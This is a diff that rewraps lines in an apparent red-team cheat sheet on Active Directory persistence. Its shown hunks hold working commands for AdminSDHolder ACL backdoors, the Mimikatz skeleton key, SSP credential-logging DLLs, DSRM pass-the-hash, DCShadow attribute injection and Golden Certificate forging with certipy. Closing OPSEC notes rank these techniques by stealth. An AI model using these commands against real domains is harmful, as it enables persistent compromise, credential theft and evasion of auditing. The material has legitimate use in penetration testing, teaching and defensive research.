@@ -2,9 +2,12 @@
 
 ## AdminSDHolder abuse
 
-- `AdminSDHolder` is a container whose ACL is propagated to all protected groups and users by `SDProp` every 60 minutes.
-- If you add an ACE to `AdminSDHolder`, it propagates to `Domain Admins`, `Enterprise Admins`, and other protected principals.
-- This survives removal of direct group membership because the ACL repropagates on the next cycle.
+- `AdminSDHolder` is a container whose ACL is propagated to all protected groups
+  and users by `SDProp` every 60 minutes.
+- If you add an ACE to `AdminSDHolder`, it propagates to `Domain Admins`,
+  `Enterprise Admins`, and other protected principals.
+- This survives removal of direct group membership because the ACL repropagates
+  on the next cycle.
 
 ```powershell
 # Grant full control to controlled user on AdminSDHolder
@@ -14,8 +17,10 @@ Add-DomainObjectAcl -TargetIdentity "CN=AdminSDHolder,CN=System,DC=domain,DC=loc
 Get-DomainObjectAcl -Identity "Domain Admins" -ResolveGUIDs | Where IdentityReferenceName -match "<user>"
 ```
 
-- Force `SDProp` immediately: `Invoke-SDPropagator` or run scheduled task `\Microsoft\Windows\ActiveDirectory\ProtectAdminGroupsTask`.
-- Cleanup requires removing the ACE from `AdminSDHolder` and waiting for the next propagation cycle.
+- Force `SDProp` immediately: `Invoke-SDPropagator` or run scheduled task
+  `\Microsoft\Windows\ActiveDirectory\ProtectAdminGroupsTask`.
+- Cleanup requires removing the ACE from `AdminSDHolder` and waiting for the
+  next propagation cycle.
 
 ```powershell
 # Force propagation now
@@ -30,7 +35,8 @@ schtasks /Run /TN "\Microsoft\Windows\ActiveDirectory\ProtectAdminGroupsTask"
 - Memory-only persistence: lost when the DC reboots.
 - Mimikatz sequence: `privilege::debug` -> `misc::skeleton`.
 - Default skeleton password: `mimikatz`.
-- Any user can authenticate with `mimikatz` over NTLM or Kerberos while the patch is active.
+- Any user can authenticate with `mimikatz` over NTLM or Kerberos while the
+  patch is active.
 
 ```text
 mimikatz # privilege::debug
@@ -44,14 +50,17 @@ evil-winrm -i <dc_ip> -u anyuser -p 'mimikatz'
 ```
 
 - Limitation: only works while the patched DC is running; reboot removes it.
-- Detection: Event ID `7045` if the Mimikatz driver/service is installed, plus unusual `LSASS` memory behavior.
+- Detection: Event ID `7045` if the Mimikatz driver/service is installed, plus
+  unusual `LSASS` memory behavior.
 
 ## SSP (Security Support Provider) backdoor
 
-- Registers a malicious SSP DLL so cleartext credentials are logged during interactive logon and service authentication.
+- Registers a malicious SSP DLL so cleartext credentials are logged during
+  interactive logon and service authentication.
 - `mimilib.dll` is copied to `C:\Windows\System32\`.
 - Captured credentials are logged to `C:\Windows\System32\kiwissp.log`.
-- This persists across reboot because the SSP is loaded from the `Security Packages` registry value.
+- This persists across reboot because the SSP is loaded from the `Security
+  Packages` registry value.
 
 ```powershell
 # In-memory only (non-persistent, lost on reboot)
@@ -64,15 +73,18 @@ reg query "HKLM\System\CurrentControlSet\Control\Lsa" /v "Security Packages"
 reg add "HKLM\System\CurrentControlSet\Control\Lsa" /v "Security Packages" /t REG_MULTI_SZ /d "kerberos\0msv1_0\0schannel\0wdigest\0tspkg\0pku2u\0mimilib" /f
 ```
 
-- `memssp` is useful for short-lived collection on a DC; the registry-backed SSP is durable but leaves disk and registry artifacts.
-- Persistent SSP typically requires reboot or `LSASS` restart to load the new package; reboot is the normal path on a DC.
+- `memssp` is useful for short-lived collection on a DC; the registry-backed SSP
+  is durable but leaves disk and registry artifacts.
+- Persistent SSP typically requires reboot or `LSASS` restart to load the new
+  package; reboot is the normal path on a DC.
 
 ## DSRM (Directory Services Restore Mode) abuse
 
 - Every DC has a local `DSRM` Administrator account separate from domain admins.
 - The password is set when the DC is promoted and is often never rotated.
 - Extract the `DSRM` hash from the local `SAM` on the DC with `lsadump::sam`.
-- Enable network logon for the `DSRM` account, then use pass-the-hash as the local Administrator on the DC.
+- Enable network logon for the `DSRM` account, then use pass-the-hash as the
+  local Administrator on the DC.
 
 ```text
 mimikatz # privilege::debug
@@ -89,14 +101,19 @@ impacket-psexec -hashes :<dsrm_hash> ".\Administrator"@<dc_ip>
 ```
 
 - This survives reboot and is independent of domain password resets.
-- Cleanup includes restoring `DsrmAdminLogonBehavior`, rotating the `DSRM` password, and clearing any added remote-access exposure.
+- Cleanup includes restoring `DsrmAdminLogonBehavior`, rotating the `DSRM`
+  password, and clearing any added remote-access exposure.
 
 ## DCShadow
 
-- Registers a rogue DC in the domain and pushes replication changes through Directory Replication Service semantics.
-- Requires `Domain Admin`-level privileges to register the fake DC objects and trigger replication.
-- Can modify sensitive attributes without generating the usual object-change audit trail tied to standard admin tooling.
-- Operationally, run two Mimikatz instances: one stages the attribute write, the other pushes replication.
+- Registers a rogue DC in the domain and pushes replication changes through
+  Directory Replication Service semantics.
+- Requires `Domain Admin`-level privileges to register the fake DC objects and
+  trigger replication.
+- Can modify sensitive attributes without generating the usual object-change
+  audit trail tied to standard admin tooling.
+- Operationally, run two Mimikatz instances: one stages the attribute write, the
+  other pushes replication.
 
 ```text
 # Instance 1 (push changes)
@@ -106,13 +123,17 @@ mimikatz # lsadump::dcshadow /object:<target_user> /attribute:primaryGroupID /va
 mimikatz # lsadump::dcshadow /push
 ```
 
-- Use cases: assign `primaryGroupID=512`, inject `SIDHistory`, modify `servicePrincipalName`, or write delegation-related attributes.
-- Standard monitoring often misses the change because it arrives through replication rather than normal LDAP administration paths.
+- Use cases: assign `primaryGroupID=512`, inject `SIDHistory`, modify
+  `servicePrincipalName`, or write delegation-related attributes.
+- Standard monitoring often misses the change because it arrives through
+  replication rather than normal LDAP administration paths.
 
 ## Golden Certificate persistence
 
-- If the AD CS CA private key is compromised, you can forge valid client-auth certificates for any user indefinitely.
-- This survives `krbtgt` resets and user password changes; only CA key rollover or CA replacement invalidates the forged cert chain.
+- If the AD CS CA private key is compromised, you can forge valid client-auth
+  certificates for any user indefinitely.
+- This survives `krbtgt` resets and user password changes; only CA key rollover
+  or CA replacement invalidates the forged cert chain.
 
 ```bash
 # Backup CA key material
@@ -125,7 +146,8 @@ certipy forge -ca-pfx ca.pfx -upn administrator@domain.local -subject 'CN=Admini
 certipy auth -pfx forged.pfx -domain domain.local -dc-ip <dc_ip>
 ```
 
-- This is one of the strongest long-term AD persistence options because trust is anchored in PKI, not in a single account secret.
+- This is one of the strongest long-term AD persistence options because trust is
+  anchored in PKI, not in a single account secret.
 
 ## Persistence comparison matrix
 
@@ -142,9 +164,15 @@ certipy auth -pfx forged.pfx -domain domain.local -dc-ip <dc_ip>
 
 ## OPSEC notes
 
-- AdminSDHolder: the backdoor propagates visibly to protected objects on the `SDProp` cycle; defenders can diff ACLs before and after propagation.
-- Skeleton Key: patching `LSASS` on a DC is brittle and may crash authentication services if AV/EDR blocks the write.
-- SSP: persistent mode leaves a DLL on disk and a registry change under `Lsa\Security Packages`; `memssp` is quieter but temporary.
-- DSRM abuse: changing `DsrmAdminLogonBehavior` is a durable registry artifact and enables local-account network logon on a DC.
-- DCShadow: requires two concurrent privileged sessions and precise replication staging on the same domain context.
-- Golden Certificate: usually the stealthiest long-term option; CA re-keying is rare, so forged cert capability can outlive account remediation.
+- AdminSDHolder: the backdoor propagates visibly to protected objects on the
+  `SDProp` cycle; defenders can diff ACLs before and after propagation.
+- Skeleton Key: patching `LSASS` on a DC is brittle and may crash authentication
+  services if AV/EDR blocks the write.
+- SSP: persistent mode leaves a DLL on disk and a registry change under
+  `Lsa\Security Packages`; `memssp` is quieter but temporary.
+- DSRM abuse: changing `DsrmAdminLogonBehavior` is a durable registry artifact
+  and enables local-account network logon on a DC.
+- DCShadow: requires two concurrent privileged sessions and precise replication
+  staging on the same domain context.
+- Golden Certificate: usually the stealthiest long-term option; CA re-keying is
+  rare, so forged cert capability can outlive account remediation.
